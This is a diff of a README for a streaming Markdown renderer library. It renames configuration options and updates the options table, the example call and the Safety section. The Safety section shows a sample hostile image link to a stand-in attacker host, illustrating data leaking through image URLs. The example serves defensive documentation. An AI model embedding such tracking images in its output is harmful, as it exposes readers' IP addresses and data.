@@ -193,7 +193,7 @@ Pass options as the second argument to `createRenderer`. All are optional, and t
 |---|---|---|
 | `throttleMs` | `50` | Minimum ms between re-renders of the open block. `0` renders on every write. |
 | `images` | `true` | Allowed image origins, like `['https://cdn.example.com']`, or `false` to show "Image not shown: alt text" instead. See [Safety](#safety). |
-| `html` | `true` | Which safe tags become elements, like `<kbd>` and `<details>`: `true` for all, a list to keep only some, or `false` to show them as text (except `<br>`). |
+| `allowedHtmlTags` | `true` | Which safe tags become elements, like `<kbd>` and `<details>`: `true` for all, a list to keep only some, or `false` to show them as text (except `<br>`). |
 | `highlight` | none | `(el, code, lang) => void`, called for each finished code block. `limmat/highlight` provides one. It can also draw diagrams ([mermaid recipe](https://github.com/DaanRosendal/limmat/blob/master/docs/mermaid.md)). |
 | `renderMath` | none | `(el, tex, { display, open }) => void`, called once for each finished formula (`\(x\)`, `\[x\]`, `$$x$$`, and `$x$`), and with `open: true` while one is still arriving. Fill `el` with your math library's output. It may return a promise. `limmat/katex` provides one. Without it, math stays text. |
 | `singleDollarMath` | `true` | With `renderMath` set, `$x^2$` is math, and prices like `$5 and $10` stay text. `false` keeps math to `\(x\)`, `\[x\]`, and `$$x$$`. |
@@ -201,18 +201,18 @@ Pass options as the second argument to `createRenderer`. All are optional, and t
 | `citations` | `false` | `[1]`, `[1, 2]`, and `[web:1]` become small buttons, for answers that cite sources by number. limmat knows no URLs: handle clicks with `onCitationClick`. |
 | `onLinkClick` | none | `(href, event) => boolean`. Return `true` to handle the click yourself. |
 | `onCitationClick` | none | `(id, event) => void`, called when a citation is clicked, with its id as written (`'1'` or `'web:1'`). |
-| `isInternalPath` | all paths | `(path) => boolean`. Decides which paths like `/docs/x` or `guide.md` become links. Check the whole path. |
+| `isPathAllowed` | all paths | `(path) => boolean`. Decides which paths like `/docs/x` or `guide.md` become links. Check the whole path. |
 | `allowedProtocols` | `https`, `http`, `mailto`, and 4 more | Protocols that become links. The default also includes `tel`, `irc`, `ircs`, and `xmpp`. Others show as text. A protocol you list is trusted, except `javascript`, `data`, and `vbscript`, which are always refused. |
-| `externalLinksNewTab` | `true` | `false` opens links in the same tab. |
+| `openLinksInNewTab` | `true` | `false` opens links in the same tab. |
 | `classPrefix` | `'limmat'` | Prefix for generated classes: letters, digits, `_`, and `-`, starting with a letter or `_`. The bundled CSS only styles the default. |
-| `labels` | English | Text for the Copy button, screen readers, and alert titles: `copy`, `copied`, `table`, `done`, `todo`, `imageNotShown`, `footnotes`, `backref`, `citation`, `note`, `tip`, `important`, `warning`, `caution`. An empty label uses the default. |
+| `labels` | English | Text for the Copy button, screen readers, and alert titles: `copy`, `copied`, `table`, `taskChecked`, `taskUnchecked`, `imageNotShown`, `footnotes`, `footnoteBackref`, `citation`, `note`, `tip`, `important`, `warning`, `caution`. An empty label uses the default. |
 
 For example:
 
 ```ts
 createRenderer(el, {
   images: ['https://cdn.example.com'],
-  html: ['kbd', 'sub', 'sup'], // no <details>
+  allowedHtmlTags: ['kbd', 'sub', 'sup'], // no <details>
   highlight: speedHighlight(),
   onLinkClick: (href) => {
     if (!href.startsWith('/docs/')) return false;
@@ -226,7 +226,7 @@ createRenderer(el, {
 ## Safety
 
 - HTML: limmat never writes an HTML string into the page, so it works under a strict CSP and Trusted Types. Raw HTML shows as text, except a few attribute-free tags and collapsible `<details>`.
-- Links: only an allowed protocol (`allowedProtocols`) or a site or relative path (`isInternalPath`) becomes a link (see [Options](#options)).
+- Links: only an allowed protocol (`allowedProtocols`) or a site or relative path (`isPathAllowed`) becomes a link (see [Options](#options)).
 - Images: they load without a click, so a hostile reply can embed `![](https://evil.example/?x=...)`. The request reveals the reader's IP address and carries whatever the reply put in the URL. Pass `images: ['https://your-cdn.example']` or `images: false` to limit that.
 - Highlighter: the optional highlighter passes code to `@speed-highlight/core`, which builds HTML itself.
 - Math: the optional `renderMath` runs your math library, and limmat does not check what it builds. Keep KaTeX's `trust` off (`limmat/katex` does), and see [SECURITY.md](https://github.com/DaanRosendal/limmat/blob/master/SECURITY.md).
